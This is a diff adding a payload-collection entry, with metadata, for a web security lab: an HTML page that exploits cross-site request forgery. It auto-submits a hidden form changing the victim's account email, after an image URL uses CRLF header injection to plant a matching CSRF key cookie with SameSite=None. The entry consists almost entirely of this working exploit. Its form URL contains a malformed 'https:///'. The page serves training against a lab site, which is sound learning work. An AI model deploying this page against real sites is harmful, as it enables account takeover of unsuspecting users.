@@ -1,0 +1,34 @@
+id: wsa/csrf/lab-05/csrf-lab-05.html
+title: csrf-lab-05.html
+category: Payloads
+tool: null
+vuln_class: Csrf
+tags:
+- wsa
+- csrf
+- html
+source_repo: Web-Security-Academy-Series
+source_path: csrf/lab-05/csrf-lab-05.html
+source_url: https://github.com/LinuxUser255/Web-Security-Academy-Series/blob/main/csrf/lab-05/csrf-lab-05.html
+source_license: GPL-3.0-or-later
+upstream_hash: 7b697805dc1d010e1889bf3a6ceb2aaeefe7485164654b5945ac5419468f6c8a
+ingest_hash: 20a44e122dc93c4f2e8e8dc6fb7f840b0c57432f52067d0e33b1781df76bf170
+canonical: false
+flagged_for_review: false
+pending_upstream_hash: ''
+body_md: |-
+  # csrf-lab-05.html
+
+  ```html
+  <html>
+      <body>
+          <h1>Hello World!</h1>
+          <form action="https:///0a33009903154da184367954005e0013.web-security-academy.net/my-account/change-email" method="post" id="csrf-form">
+              <input type="hidden" name="email" value="test5@test.ca">
+              <input type="hidden" name="csrf" value="UYjqwyyGyrsnr8qGu5adRFltwGbIS8S6">
+          </form>
+
+          <img src="https://0a33009903154da184367954005e0013.web-security-academy.net/?search=hat%0d%0aSet-Cookie:%20csrfKey=04WkQgPVzQFtURvOaoJEwc04UjhQb5Gb%3b%20SameSite=None" onerror="document.forms[0].submit()">
+      </body>
+  </html>
+  ```
